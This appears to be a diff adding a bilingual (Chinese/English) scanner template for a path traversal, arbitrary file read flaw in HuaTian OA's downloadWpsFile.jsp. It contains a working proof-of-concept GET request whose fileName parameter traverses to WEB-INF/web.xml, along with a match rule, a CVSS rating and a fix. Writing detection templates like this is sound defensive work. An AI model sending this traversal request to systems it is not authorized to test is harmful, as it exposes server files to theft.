@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-huatian-downloadwps-file-read
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/OAapp/jsp/downloadWpsFile.jsp?fileName=../../../../../../htoa/Tomcat/webapps/ROOT/WEB-INF/web.xml'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: fileName 参数穿越读取应用自身 WEB-INF/web.xml 验证
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: '<web-app'
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: '7.5'
+Fingerprint: 华天动力OA
+Lang: [java]
+Tags: [file-read]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华天动力 OA downloadWpsFile.jsp 任意文件读取
+    Description: |
+      华天动力 OA /OAapp/jsp/downloadWpsFile.jsp 的 fileName 参数未做路径校验，
+      可穿越读取服务器任意文件。
+      判定依据（文件内容回显）：读取 WEB-INF/web.xml，只有响应包含 <web-app 部署描述符特征
+      才判定漏洞，误报率低。
+      已知边界：覆盖 htoa/Tomcat 默认部署路径。
+    Solution: |
+      对 fileName 做白名单校验；下载接口加鉴权。
+  en:
+    Name: HuaTian OA downloadWpsFile.jsp Arbitrary File Read
+    Description: |
+      The fileName parameter of HuaTian OA /OAapp/jsp/downloadWpsFile.jsp lacks path validation,
+      allowing traversal reads of arbitrary files.
+      Detection (file content echo): reads WEB-INF/web.xml and requires the <web-app descriptor
+      signature in the response.
+      Known limits: covers the default htoa/Tomcat deployment path.
+    Solution: |
+      Whitelist fileName; authenticate the download endpoint.
